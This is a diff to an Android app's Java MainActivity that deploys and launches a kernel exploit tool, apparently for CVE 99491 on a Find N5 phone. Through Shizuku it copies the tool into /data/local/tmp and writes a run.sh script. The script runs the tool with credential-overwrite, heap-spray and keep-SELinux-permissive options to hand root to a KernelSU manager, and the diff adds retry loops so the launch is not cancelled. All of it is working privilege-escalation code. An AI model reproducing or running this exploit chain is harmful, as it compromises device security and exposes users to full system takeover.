@@ -1596,37 +1596,58 @@ public class MainActivity extends Activity {
         copyAsset("uhidroot_tool", new File(dir, "tool"));
         copyAsset("late-load.sh", new File(dir, "late-load.sh"));
         copyAsset(profileAsset, new File(dir, "profile.json"));
-        String src = dir.getAbsolutePath();
         String work = "/data/local/tmp/cve99491_findn5";
         String logPath = "/data/local/tmp/cve99491_run.log";
-        String prepCmd = "rm -rf " + work + " && mkdir -p " + work
-                + " && cp '" + src + "/tool' " + work + "/tool"
-                + " && cp '" + src + "/profile.json' " + work + "/profile.json"
-                + " && cp '" + src + "/late-load.sh' " + work + "/late-load.sh"
-                + " && chmod 755 " + work + "/tool " + work + "/late-load.sh";
-        String shellCmd = "OUT=" + work + "/late-load.txt sh " + work + "/late-load.sh";
-        String runCmd = "cd " + work
-                + " && CVE99491_SPRAY_UDP=1 CVE99491_KEEP_PERMISSIVE=1"
-                + " MGR_PKG=" + managerPkg
-                + " CVE99491_KSU_MANAGER=" + managerPkg
-                + " CVE99491_SHELL_CMD='" + shellCmd + "'"
-                + " ./tool --mode=real_cred --force-fire --spray 4096"
-                + " --spread 4096 300 --profile ./profile.json --workdir " + work
-                + " 2>&1";
-        /* Start prep + tool in the background.  A sync Shizuku exec of the
-         * whole chain was being cancelled with "Command cancelled by user"
-         * on some devices; the Timer path works because its exec returns
-         * immediately and the work runs in the background. */
-        String bgCmd = "rm -f " + logPath + "; ( " + prepCmd + " && " + runCmd
-                + "; echo TOOL_RC=$? ) > " + logPath + " 2>&1 & echo UHIDROOT_STARTED";
+        File runSh = new File(dir, "run.sh");
+        String runText = "#!/system/bin/sh\n"
+                + "cd " + work + " || exit 1\n"
+                + "OUT=" + work + "/late-load.txt\n"
+                + "export MGR_PKG='" + managerPkg + "'\n"
+                + "export CVE99491_KSU_MANAGER='" + managerPkg + "'\n"
+                + "export CVE99491_SPRAY_UDP=1\n"
+                + "export CVE99491_KEEP_PERMISSIVE=1\n"
+                + "export CVE99491_SHELL_CMD=\"OUT=" + work
+                + "/late-load.txt sh " + work + "/late-load.sh\"\n"
+                + "./tool --mode=real_cred --force-fire --spray 4096"
+                + " --spread 4096 300 --profile ./profile.json --workdir "
+                + work + "\n"
+                + "echo TOOL_RC=$?\n";
+        java.io.FileOutputStream fos = new java.io.FileOutputStream(runSh);
+        try { fos.write(runText.getBytes("UTF-8")); } finally { fos.close(); }
+        String src = dir.getAbsolutePath();
+        /* Keep each Shizuku newProcess command short.  The old one-shot
+         * deploy command was being cancelled with "Command cancelled by
+         * user" before the tool ever started. */
+        String[] preps = {
+                "mkdir -p " + work,
+                "cp '" + src + "/tool' " + work + "/tool",
+                "cp '" + src + "/profile.json' " + work + "/profile.json",
+                "cp '" + src + "/late-load.sh' " + work + "/late-load.sh",
+                "cp '" + src + "/run.sh' " + work + "/run.sh",
+                "chmod 755 " + work + "/tool " + work + "/late-load.sh "
+                        + work + "/run.sh"
+        };
+        for (String pc : preps) {
+            String out = "";
+            for (int attempt = 0; attempt < 3; attempt++) {
+                if (attempt > 0) Thread.sleep(500);
+                out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc},
+                        baseEnv, "/");
+                if (!out.contains("Command cancelled by user")) break;
+            }
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("99491 部署失败: " + out.trim());
+        }
         String launch = "";
+        String bg = "setsid sh " + work + "/run.sh > " + logPath
+                + " 2>&1 & echo UHIDROOT_STARTED";
         for (int attempt = 0; attempt < 3; attempt++) {
-            if (attempt > 0) Thread.sleep(800);
-            launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bgCmd},
+            if (attempt > 0) Thread.sleep(500);
+            launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg},
                     baseEnv, "/");
             if (!launch.contains("Command cancelled by user")) break;
         }
-        append("[*] 部署并启动 99491 Find N5: " + launch.trim());
+        append("[*] 启动 99491: " + launch.trim());
         if (!launch.contains("UHIDROOT_STARTED"))
             throw new Exception("99491 启动失败: " + launch.trim());
         String last = "";
